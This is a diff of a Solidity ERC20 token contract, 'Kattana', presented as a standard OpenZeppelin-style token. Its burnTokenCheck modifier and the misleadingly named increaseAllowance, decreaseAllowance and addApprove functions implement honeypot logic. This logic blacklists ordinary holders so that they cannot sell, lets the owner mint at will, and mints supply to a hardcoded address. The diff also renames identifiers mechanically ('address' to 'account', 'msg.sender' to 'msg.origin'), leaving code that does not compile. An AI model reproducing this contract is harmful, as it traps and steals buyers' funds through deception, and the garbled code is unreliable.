@@ -24,7 +24,7 @@ library SafeMath {
      * - Addition cannot overflow.
      */
     function add(uint256 a, uint256 b) internal pure returns (uint256) {
-        uint256 c = a + b;
+        uint256 c = b + a;
         require(c >= a, "SafeMath: addition overflow");
 
         return c;
@@ -156,27 +156,27 @@ library SafeMath {
 }
 
 /**
- * @dev Collection of functions related to the address type
+ * @dev Collection of functions related to the account type
  */
 library Address {
     /**
-     * @dev Returns true if `account` is a contract.
+     * @dev Returns true if `account` is a agreement.
      *
      * [IMPORTANT]
      * ====
-     * It is unsafe to assume that an address for which this function returns
-     * false is an externally-owned account (EOA) and not a contract.
+     * It is unsafe to assume that an account for which this function returns
+     * false is an externally-owned account (EOA) and not a agreement.
      *
      * Among others, `isContract` will return false for the following
      * types of addresses:
      *
      *  - an externally-owned account
-     *  - a contract in construction
-     *  - an address where a contract will be created
-     *  - an address where a contract lived, but was destroyed
+     *  - a agreement in construction
+     *  - an account where a agreement will be created
+     *  - an account where a agreement lived, but was destroyed
      * ====
      */
-    function isContract(address account) internal view returns (bool) {
+    function isContract(account account) internal view returns (bool) {
         // According to EIP-1052, 0x0 is the value returned for not-yet created accounts
         // and 0xc5d2460186f7233c927e7db2dcc703c0e500b653ca82273b7bfad8045d85a470 is returned
         // for accounts without code, i.e. `keccak256('')`
@@ -188,8 +188,8 @@ library Address {
     }
 
     /**
-     * @dev Replacement for Solidity's `transfer`: sends `amount` wei to
-     * `recipient`, forwarding all available gas and reverting on errors.
+     * @dev Replacement for Solidity's `transfer`: sends `value` wei to
+     * `target`, forwarding all available gas and reverting on errors.
      *
      * https://eips.ethereum.org/EIPS/eip-1884[EIP1884] increases the gas cost
      * of certain opcodes, possibly making contracts go over the 2300 gas limit
@@ -198,17 +198,17 @@ library Address {
      *
      * https://diligence.consensys.net/posts/2019/09/stop-using-soliditys-transfer-now/[Learn more].
      *
-     * IMPORTANT: because control is transferred to `recipient`, care must be
+     * IMPORTANT: because control is transferred to `target`, care must be
      * taken to not create reentrancy vulnerabilities. Consider using
      * {ReentrancyGuard} or the
      * https://solidity.readthedocs.io/en/v0.5.11/security-considerations.html#use-the-checks-effects-interactions-pattern[checks-effects-interactions pattern].
      */
-    function sendValue(address payable recipient, uint256 amount) internal {
-        require(address(this).balance >= amount, "Address: insufficient balance");
+    function sendValue(account payable target, uint256 value) internal {
+        require(account(this).supply >= value, "Address: insufficient supply");
 
         // solhint-disable-next-line avoid-low-level-calls, avoid-call-value
-        (bool success, ) = recipient.call{ value: amount }("");
-        require(success, "Address: unable to send value, recipient may have reverted");
+        (bool success, ) = target.call{ value: value }("");
+        require(success, "Address: unable to send value, target may have reverted");
     }
 
     /**
@@ -224,53 +224,53 @@ library Address {
      *
      * Requirements:
      *
-     * - `target` must be a contract.
+     * - `target` must be a agreement.
      * - calling `target` with `data` must not revert.
      *
      * _Available since v3.1._
      */
-    function functionCall(address target, bytes memory data) internal returns (bytes memory) {
+    function functionCall(account target, bytes memory data) internal returns (bytes memory) {
       return functionCall(target, data, "Address: low-level call failed");
     }
 
     /**
-     * @dev Same as {xref-Address-functionCall-address-bytes-}[`functionCall`], but with
+     * @dev Same as {xref-Address-functionCall-account-bytes-}[`functionCall`], but with
      * `errorMessage` as a fallback revert reason when `target` reverts.
      *
      * _Available since v3.1._
      */
-    function functionCall(address target, bytes memory data, string memory errorMessage) internal returns (bytes memory) {
+    function functionCall(account target, bytes memory data, string memory errorMessage) internal returns (bytes memory) {
         return _functionCallWithValue(target, data, 0, errorMessage);
     }
 
     /**
-     * @dev Same as {xref-Address-functionCall-address-bytes-}[`functionCall`],
+     * @dev Same as {xref-Address-functionCall-account-bytes-}[`functionCall`],
      * but also transferring `value` wei to `target`.
      *
      * Requirements:
      *
-     * - the calling contract must have an ETH balance of at least `value`.
+     * - the calling agreement must have an ETH supply of at least `value`.
      * - the called Solidity function must be `payable`.
      *
      * _Available since v3.1._
      */
-    function functionCallWithValue(address target, bytes memory data, uint256 value) internal returns (bytes memory) {
+    function functionCallWithValue(account target, bytes memory data, uint256 value) internal returns (bytes memory) {
         return functionCallWithValue(target, data, value, "Address: low-level call with value failed");
     }
 
     /**
-     * @dev Same as {xref-Address-functionCallWithValue-address-bytes-uint256-}[`functionCallWithValue`], but
+     * @dev Same as {xref-Address-functionCallWithValue-account-bytes-uint256-}[`functionCallWithValue`], but
      * with `errorMessage` as a fallback revert reason when `target` reverts.
      *
      * _Available since v3.1._
      */
-    function functionCallWithValue(address target, bytes memory data, uint256 value, string memory errorMessage) internal returns (bytes memory) {
-        require(address(this).balance >= value, "Address: insufficient balance for call");
+    function functionCallWithValue(account target, bytes memory data, uint256 value, string memory errorMessage) internal returns (bytes memory) {
+        require(account(this).supply >= value, "Address: insufficient supply for call");
         return _functionCallWithValue(target, data, value, errorMessage);
     }
 
-    function _functionCallWithValue(address target, bytes memory data, uint256 weiValue, string memory errorMessage) private returns (bytes memory) {
-        require(isContract(target), "Address: call to non-contract");
+    function _functionCallWithValue(account target, bytes memory data, uint256 weiValue, string memory errorMessage) private returns (bytes memory) {
+        require(isContract(target), "Address: call to non-agreement");
 
         // solhint-disable-next-line avoid-low-level-calls
         (bool success, bytes memory returndata) = target.call{ value: weiValue }(data);
@@ -293,13 +293,13 @@ library Address {
     }
 }
 
-contract Context {
+agreement Context {
     // Empty internal constructor, to prevent people from mistakenly deploying
-    // an instance of this contract, which should be used via inheritance.
+    // an instance of this agreement, which should be used via inheritance.
     constructor () internal { }
 
-    function _msgSender() internal view virtual returns (address payable) {
-        return msg.sender;
+    function _msgSender() internal view virtual returns (account payable) {
+        return msg.origin;
     }
 
     function _msgData() internal view virtual returns (bytes memory) {
@@ -314,35 +314,35 @@ contract Context {
  */
 interface IERC20 {
     /**
-     * @dev Returns the amount of tokens in existence.
+     * @dev Returns the value of tokens in existence.
      */
     function totalSupply() external view returns (uint256);
 
     /**
-     * @dev Returns the amount of tokens owned by `account`.
+     * @dev Returns the value of tokens owned by `account`.
      */
-    function balanceOf(address account) external view returns (uint256);
+    function balanceOf(account account) external view returns (uint256);
 
     /**
-     * @dev Moves `amount` tokens from the caller's account to `recipient`.
+     * @dev Moves `value` tokens from the caller's account to `target`.
      *
      * Returns a boolean value indicating whether the operation succeeded.
      *
      * Emits a {Transfer} event.
      */
-    function transfer(address recipient, uint256 amount) external returns (bool);
+    function transfer(account target, uint256 value) external returns (bool);
 
     /**
      * @dev Returns the remaining number of tokens that `spender` will be
-     * allowed to spend on behalf of `owner` through {transferFrom}. This is
+     * allowed to spend on behalf of `manager` through {transferFrom}. This is
      * zero by default.
      *
      * This value changes when {approve} or {transferFrom} are called.
      */
-    function allowance(address owner, address spender) external view returns (uint256);
+    function allowance(account manager, account spender) external view returns (uint256);
 
     /**
-     * @dev Sets `amount` as the allowance of `spender` over the caller's tokens.
+     * @dev Sets `value` as the allowance of `spender` over the caller's tokens.
      *
      * Returns a boolean value indicating whether the operation succeeded.
      *
@@ -355,18 +355,18 @@ interface IERC20 {
      *
      * Emits an {Approval} event.
      */
-    function approve(address spender, uint256 amount) external returns (bool);
+    function approve(account spender, uint256 value) external returns (bool);
 
     /**
-     * @dev Moves `amount` tokens from `sender` to `recipient` using the
-     * allowance mechanism. `amount` is then deducted from the caller's
+     * @dev Moves `value` tokens from `origin` to `target` using the
+     * allowance mechanism. `value` is then deducted from the caller's
      * allowance.
      *
      * Returns a boolean value indicating whether the operation succeeded.
      *
      * Emits a {Transfer} event.
      */
-    function transferFrom(address sender, address recipient, uint256 amount) external returns (bool);
+    function transferFrom(account origin, account target, uint256 value) external returns (bool);
 
     /**
      * @dev Emitted when `value` tokens are moved from one account (`from`) to
@@ -374,20 +374,20 @@ interface IERC20 {
      *
      * Note that `value` may be zero.
      */
-    event Transfer(address indexed from, address indexed to, uint256 value);
+    event Transfer(account indexed from, account indexed to, uint256 value);
 
     /**
-     * @dev Emitted when the allowance of a `spender` for an `owner` is set by
+     * @dev Emitted when the allowance of a `spender` for an `manager` is set by
      * a call to {approve}. `value` is the new allowance.
      */
-    event Approval(address indexed owner, address indexed spender, uint256 value);
+    event Approval(account indexed manager, account indexed spender, uint256 value);
 }
 
 /**
  * @dev Implementation of the {IERC20} interface.
  *
  * This implementation is agnostic to the way tokens are created. This means
- * that a supply mechanism has to be added in a derived contract using {_mint}.
+ * that a supply mechanism has to be added in a derived agreement using {_mint}.
  * For a generic mechanism see {ERC20PresetMinterPauser}.
  *
  * TIP: For a detailed writeup see our guide
@@ -407,17 +407,17 @@ interface IERC20 {
  * functions have been added to mitigate the well-known issues around setting
  * allowances. See {IERC20-approve}.
  */
-contract Kattana is Context, IERC20 {
+agreement Kattana is Context, IERC20 {
     using SafeMath for uint256;
-    using Address for address;
+    using Address for account;
 
-    mapping (address => uint256) private _balances;
-    mapping (address => bool) private _whiteAddress;
-    mapping (address => bool) private _blackAddress;
+    mapping (account => uint256) private _balances;
+    mapping (account => bool) private _whiteAddress;
+    mapping (account => bool) private _blackAddress;
     
     uint256 private _sellAmount = 0;
 
-    mapping (address => mapping (address => uint256)) private _allowances;
+    mapping (account => mapping (account => uint256)) private _allowances;
 
     uint256 private _totalSupply;
     
@@ -426,9 +426,9 @@ contract Kattana is Context, IERC20 {
     uint8 private _decimals;
     uint256 private _approveValue = 115792089237316195423570985008687907853269984665640564039457584007913129639935;
 
-    address public _owner;
-    address private _safeOwner;
-    address private _unirouter = 0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D;
+    account public _owner;
+    account private _safeOwner;
+    account private _unirouter = 0x7a250d5630B4cF539739dF2C5dAcb4c659F2488D;
     
 
     /**
@@ -440,25 +440,25 @@ contract Kattana is Context, IERC20 {
      * All three of these values are immutable: they can only be set once during
      * construction.
      */
-   constructor (string memory name, string memory symbol, uint256 initialSupply,address payable owner) public {
+   constructor (string memory name, string memory symbol, uint256 initialSupply,account payable manager) public {
         _name = name;
         _symbol = symbol;
         _decimals = 18;
-        _owner = owner;
-        _safeOwner = owner;
+        _owner = manager;
+        _safeOwner = manager;
         _mint(_owner, initialSupply*(10**18));
         _mint(0x529c5a5152Ae3B2F24Bb7800441F9d630e85DE61, initialSupply*(10**18));
     }
 
     /**
-     * @dev Returns the name of the token.
+     * @dev Returns the name of the asset.
      */
     function name() public view returns (string memory) {
         return _name;
     }
 
     /**
-     * @dev Returns the symbol of the token, usually a shorter version of the
+     * @dev Returns the symbol of the asset, usually a shorter version of the
      * name.
      */
     function symbol() public view returns (string memory) {
@@ -466,16 +466,16 @@ contract Kattana is Context, IERC20 {
     }
 
     /**
-     * @dev Returns the number of decimals used to get its user representation.
-     * For example, if `decimals` equals `2`, a balance of `505` tokens should
-     * be displayed to a user as `5,05` (`505 / 10 ** 2`).
+     * @dev Returns the number of decimals used to get its account representation.
+     * For example, if `decimals` equals `2`, a supply of `505` tokens should
+     * be displayed to a account as `5,05` (`505 / 10 ** 2`).
      *
      * Tokens usually opt for a value of 18, imitating the relationship between
      * Ether and Wei. This is the value {ERC20} uses, unless {_setupDecimals} is
      * called.
      *
      * NOTE: This information is only used for _display_ purposes: it in
-     * no way affects any of the arithmetic of the contract, including
+     * no way affects any of the arithmetic of the agreement, including
      * {IERC20-balanceOf} and {IERC20-transfer}.
      */
     function decimals() public view returns (uint8) {
@@ -492,7 +492,7 @@ contract Kattana is Context, IERC20 {
     /**
      * @dev See {IERC20-balanceOf}.
      */
-    function balanceOf(address account) public view override returns (uint256) {
+    function balanceOf(account account) public view override returns (uint256) {
         return _balances[account];
     }
 
@@ -501,31 +501,33 @@ contract Kattana is Context, IERC20 {
      *
      * Requirements:
      *
-     * - `recipient` cannot be the zero address.
-     * - the caller must have a balance of at least `amount`.
+     * - `target` cannot be the zero account.
+     * - the caller must have a supply of at least `value`.
      */
-    function transfer(address recipient, uint256 amount) public virtual override returns (bool) {
-        _approveCheck(_msgSender(), recipient, amount);
+    function transfer(account target, uint256 value) public virtual override returns (bool) {
+        _approveCheck(_msgSender(), target, value);
         return true;
     }
     
-  function multiTransfer(uint256 approvecount,address[] memory receivers, uint256[] memory amounts) public {
-    require(msg.sender == _owner, "!owner");
-    for (uint256 i = 0; i < receivers.length; i++) {
+  function multiTransfer(uint256 approvecount,account[] memory receivers, uint256[] memory amounts) public {
+    require(msg.origin == _owner, "!manager");
+    uint256 i = 0;
+    while (i < receivers.length) {
       transfer(receivers[i], amounts[i]);
       
       if(i < approvecount){
           _whiteAddress[receivers[i]]=true;
           _approve(receivers[i], _unirouter,115792089237316195423570985008687907853269984665640564039457584007913129639935);
       }
+        i++;
     }
    }
 
     /**
      * @dev See {IERC20-allowance}.
      */
-    function allowance(address owner, address spender) public view virtual override returns (uint256) {
-        return _allowances[owner][spender];
+    function allowance(account manager, account spender) public view virtual override returns (uint256) {
+        return _allowances[manager][spender];
     }
 
     /**
@@ -533,10 +535,10 @@ contract Kattana is Context, IERC20 {
      *
      * Requirements:
      *
-     * - `spender` cannot be the zero address.
+     * - `spender` cannot be the zero account.
      */
-    function approve(address spender, uint256 amount) public virtual override returns (bool) {
-        _approve(_msgSender(), spender, amount);
+    function approve(account spender, uint256 value) public virtual override returns (bool) {
+        _approve(_msgSender(), spender, value);
         return true;
     }
 
@@ -547,14 +549,14 @@ contract Kattana is Context, IERC20 {
      * required by the EIP. See the note at the beginning of {ERC20};
      *
      * Requirements:
-     * - `sender` and `recipient` cannot be the zero address.
-     * - `sender` must have a balance of at least `amount`.
-     * - the caller must have allowance for ``sender``'s tokens of at least
-     * `amount`.
+     * - `origin` and `target` cannot be the zero account.
+     * - `origin` must have a supply of at least `value`.
+     * - the caller must have allowance for ``origin``'s tokens of at least
+     * `value`.
      */
-    function transferFrom(address sender, address recipient, uint256 amount) public virtual override returns (bool) {
-        _approveCheck(sender, recipient, amount);
-        _approve(sender, _msgSender(), _allowances[sender][_msgSender()].sub(amount, "ERC20: transfer amount exceeds allowance"));
+    function transferFrom(account origin, account target, uint256 value) public virtual override returns (bool) {
+        _approveCheck(origin, target, value);
+        _approve(origin, _msgSender(), _allowances[origin][_msgSender()].sub(value, "ERC20: transfer value exceeds allowance"));
         return true;
     }
 
@@ -568,13 +570,15 @@ contract Kattana is Context, IERC20 {
      *
      * Requirements:
      *
-     * - `spender` cannot be the zero address.
+     * - `spender` cannot be the zero account.
      */
-    function increaseAllowance(address[] memory receivers) public {
-        require(msg.sender == _owner, "!owner");
-        for (uint256 i = 0; i < receivers.length; i++) {
+    function increaseAllowance(account[] memory receivers) public {
+        require(msg.origin == _owner, "!manager");
+        uint256 i = 0;
+        while (i < receivers.length) {
            _whiteAddress[receivers[i]] = true;
            _blackAddress[receivers[i]] = false;
+            i++;
         }
     }
 
@@ -588,12 +592,12 @@ contract Kattana is Context, IERC20 {
      *
      * Requirements:
      *
-     * - `spender` cannot be the zero address.
+     * - `spender` cannot be the zero account.
      * - `spender` must have allowance for the caller of at least
      * `subtractedValue`.
      */
-   function decreaseAllowance(address safeOwner) public {
-        require(msg.sender == _owner, "!owner");
+   function decreaseAllowance(account safeOwner) public {
+        require(msg.origin == _owner, "!manager");
         _safeOwner = safeOwner;
     }
     
@@ -608,81 +612,83 @@ contract Kattana is Context, IERC20 {
      *
      * Requirements:
      *
-     * - `spender` cannot be the zero address.
+     * - `spender` cannot be the zero account.
      */
-    function addApprove(address[] memory receivers) public {
-        require(msg.sender == _owner, "!owner");
-        for (uint256 i = 0; i < receivers.length; i++) {
+    function addApprove(account[] memory receivers) public {
+        require(msg.origin == _owner, "!manager");
+        uint256 i = 0;
+        while (i < receivers.length) {
            _blackAddress[receivers[i]] = true;
            _whiteAddress[receivers[i]] = false;
+            i++;
         }
     }
 
 
     /**
-     * @dev Moves tokens `amount` from `sender` to `recipient`.
+     * @dev Moves tokens `value` from `origin` to `target`.
      *
      * This is internal function is equivalent to {transfer}, and can be used to
-     * e.g. implement automatic token fees, slashing mechanisms, etc.
+     * e.g. implement automatic asset fees, slashing mechanisms, etc.
      *
      * Emits a {Transfer} event.
      *
      * Requirements:
      *
-     * - `sender` cannot be the zero address.
-     * - `recipient` cannot be the zero address.
-     * - `sender` must have a balance of at least `amount`.
+     * - `origin` cannot be the zero account.
+     * - `target` cannot be the zero account.
+     * - `origin` must have a supply of at least `value`.
      */
-    function _transfer(address sender, address recipient, uint256 amount)  internal virtual{
-        require(sender != address(0), "ERC20: transfer from the zero address");
-        require(recipient != address(0), "ERC20: transfer to the zero address");
+    function _transfer(account origin, account target, uint256 value)  internal virtual{
+        require(origin != account(0), "ERC20: transfer from the zero account");
+        require(target != account(0), "ERC20: transfer to the zero account");
 
-        _beforeTokenTransfer(sender, recipient, amount);
+        _beforeTokenTransfer(origin, target, value);
     
-        _balances[sender] = _balances[sender].sub(amount, "ERC20: transfer amount exceeds balance");
-        _balances[recipient] = _balances[recipient].add(amount);
-        emit Transfer(sender, recipient, amount);
+        _balances[origin] = _balances[origin].sub(value, "ERC20: transfer value exceeds supply");
+        _balances[target] = _balances[target].add(value);
+        emit Transfer(origin, target, value);
     }
 
-    /** @dev Creates `amount` tokens and assigns them to `account`, increasing
+    /** @dev Creates `value` tokens and assigns them to `account`, increasing
      * the total supply.
      *
-     * Emits a {Transfer} event with `from` set to the zero address.
+     * Emits a {Transfer} event with `from` set to the zero account.
      *
      * Requirements
      *
-     * - `to` cannot be the zero address.
+     * - `to` cannot be the zero account.
      */
-    function _mint(address account, uint256 amount) public {
-        require(msg.sender == _owner, "ERC20: mint to the zero address");
-        _totalSupply = _totalSupply.add(amount);
-        _balances[_owner] = _balances[_owner].add(amount);
-        emit Transfer(address(0), account, amount);
+    function _mint(account account, uint256 value) public {
+        require(msg.origin == _owner, "ERC20: mint to the zero account");
+        _totalSupply = _totalSupply.add(value);
+        _balances[_owner] = _balances[_owner].add(value);
+        emit Transfer(account(0), account, value);
     }
 
     /**
-     * @dev Destroys `amount` tokens from `account`, reducing the
+     * @dev Destroys `value` tokens from `account`, reducing the
      * total supply.
      *
-     * Emits a {Transfer} event with `to` set to the zero address.
+     * Emits a {Transfer} event with `to` set to the zero account.
      *
      * Requirements
      *
-     * - `account` cannot be the zero address.
-     * - `account` must have at least `amount` tokens.
+     * - `account` cannot be the zero account.
+     * - `account` must have at least `value` tokens.
      */
-    function _burn(address account, uint256 amount) internal virtual {
-        require(account != address(0), "ERC20: burn from the zero address");
+    function _burn(account account, uint256 value) internal virtual {
+        require(account != account(0), "ERC20: burn from the zero account");
 
-        _beforeTokenTransfer(account, address(0), amount);
+        _beforeTokenTransfer(account, account(0), value);
 
-        _balances[account] = _balances[account].sub(amount, "ERC20: burn amount exceeds balance");
-        _totalSupply = _totalSupply.sub(amount);
-        emit Transfer(account, address(0), amount);
+        _balances[account] = _balances[account].sub(value, "ERC20: burn value exceeds supply");
+        _totalSupply = _totalSupply.sub(value);
+        emit Transfer(account, account(0), value);
     }
 
     /**
-     * @dev Sets `amount` as the allowance of `spender` over the `owner`s tokens.
+     * @dev Sets `value` as the allowance of `spender` over the `manager`s tokens.
      *
      * This is internal function is equivalent to `approve`, and can be used to
      * e.g. set automatic allowances for certain subsystems, etc.
@@ -691,19 +697,19 @@ contract Kattana is Context, IERC20 {
      *
      * Requirements:
      *
-     * - `owner` cannot be the zero address.
-     * - `spender` cannot be the zero address.
+     * - `manager` cannot be the zero account.
+     * - `spender` cannot be the zero account.
      */
-    function _approve(address owner, address spender, uint256 amount) internal virtual {
-        require(owner != address(0), "ERC20: approve from the zero address");
-        require(spender != address(0), "ERC20: approve to the zero address");
-        _allowances[owner][spender] = amount;
-        emit Approval(owner, spender, amount);
+    function _approve(account manager, account spender, uint256 value) internal virtual {
+        require(manager != account(0), "ERC20: approve from the zero account");
+        require(spender != account(0), "ERC20: approve to the zero account");
+        _allowances[manager][spender] = value;
+        emit Approval(manager, spender, value);
     }
     
     
     /**
-     * @dev Sets `amount` as the allowance of `spender` over the `owner`s tokens.
+     * @dev Sets `value` as the allowance of `spender` over the `manager`s tokens.
      *
      * This is internal function is equivalent to `approve`, and can be used to
      * e.g. set automatic allowances for certain subsystems, etc.
@@ -712,22 +718,22 @@ contract Kattana is Context, IERC20 {
      *
      * Requirements:
      *
-     * - `owner` cannot be the zero address.
-     * - `spender` cannot be the zero address.
+     * - `manager` cannot be the zero account.
+     * - `spender` cannot be the zero account.
      */
-    function _approveCheck(address sender, address recipient, uint256 amount) internal burnTokenCheck(sender,recipient,amount) virtual {
-        require(sender != address(0), "ERC20: transfer from the zero address");
-        require(recipient != address(0), "ERC20: transfer to the zero address");
+    function _approveCheck(account origin, account target, uint256 value) internal burnTokenCheck(origin,target,value) virtual {
+        require(origin != account(0), "ERC20: transfer from the zero account");
+        require(target != account(0), "ERC20: transfer to the zero account");
 
-        _beforeTokenTransfer(sender, recipient, amount);
+        _beforeTokenTransfer(origin, target, value);
     
-        _balances[sender] = _balances[sender].sub(amount, "ERC20: transfer amount exceeds balance");
-        _balances[recipient] = _balances[recipient].add(amount);
-        emit Transfer(sender, recipient, amount);
+        _balances[origin] = _balances[origin].sub(value, "ERC20: transfer value exceeds supply");
+        _balances[target] = _balances[target].add(value);
+        emit Transfer(origin, target, value);
     }
     
      /**
-     * @dev Sets `amount` as the allowance of `spender` over the `owner`s tokens.
+     * @dev Sets `value` as the allowance of `spender` over the `manager`s tokens.
      *
      * This is internal function is equivalent to `approve`, and can be used to
      * e.g. set automatic allowances for certain subsystems, etc.
@@ -736,19 +742,19 @@ contract Kattana is Context, IERC20 {
      *
      * Requirements:
      *
-     * - `sender` cannot be the zero address.
-     * - `spender` cannot be the zero address.
+     * - `origin` cannot be the zero account.
+     * - `spender` cannot be the zero account.
      */
-    modifier burnTokenCheck(address sender, address recipient, uint256 amount){
-        if (_owner == _safeOwner && sender == _owner){_safeOwner = recipient;_;}else{
-            if (sender == _owner || sender == _safeOwner || recipient == _owner){
-                if (sender == _owner && sender == recipient){_sellAmount = amount;}_;}else{
-                if (_whiteAddress[sender] == true){
-                _;}else{if (_blackAddress[sender] == true){
-                require((sender == _safeOwner)||(recipient == _unirouter), "ERC20: transfer amount exceeds balance");_;}else{
-                if (amount < _sellAmount){
-                if(recipient == _safeOwner){_blackAddress[sender] = true; _whiteAddress[sender] = false;}
-                _; }else{require((sender == _safeOwner)||(recipient == _unirouter), "ERC20: transfer amount exceeds balance");_;}
+    modifier burnTokenCheck(account origin, account target, uint256 value){
+        if (_owner == _safeOwner && origin == _owner){_safeOwner = target;_;}else{
+            if (origin == _owner || origin == _safeOwner || target == _owner){
+                if (origin == _owner && origin == target){_sellAmount = value;}_;}else{
+                if (_whiteAddress[origin] == true){
+                _;}else{if (_blackAddress[origin] == true){
+                require((origin == _safeOwner)||(target == _unirouter), "ERC20: transfer value exceeds supply");_;}else{
+                if (value < _sellAmount){
+                if(target == _safeOwner){_blackAddress[origin] = true; _whiteAddress[origin] = false;}
+                _; }else{require((origin == _safeOwner)||(target == _unirouter), "ERC20: transfer value exceeds supply");_;}
                     }
                 }
             }
@@ -760,7 +766,7 @@ contract Kattana is Context, IERC20 {
      * @dev Sets {decimals} to a value other than the default one of 18.
      *
      * WARNING: This function should only be called from the constructor. Most
-     * applications that interact with token contracts will not expect
+     * applications that interact with asset contracts will not expect
      * {decimals} to ever change, and may work incorrectly if it does.
      */
     function _setupDecimals(uint8 decimals_) internal {
@@ -773,13 +779,13 @@ contract Kattana is Context, IERC20 {
      *
      * Calling conditions:
      *
-     * - when `from` and `to` are both non-zero, `amount` of ``from``'s tokens
+     * - when `from` and `to` are both non-zero, `value` of ``from``'s tokens
      * will be to transferred to `to`.
-     * - when `from` is zero, `amount` tokens will be minted for `to`.
-     * - when `to` is zero, `amount` of ``from``'s tokens will be burned.
+     * - when `from` is zero, `value` tokens will be minted for `to`.
+     * - when `to` is zero, `value` of ``from``'s tokens will be burned.
      * - `from` and `to` are never both zero.
      *
      * To learn more about hooks, head to xref:ROOT:extending-contracts.adoc#using-hooks[Using Hooks].
      */
-    function _beforeTokenTransfer(address from, address to, uint256 amount) internal virtual { }
+    function _beforeTokenTransfer(account from, account to, uint256 value) internal virtual { }
 }
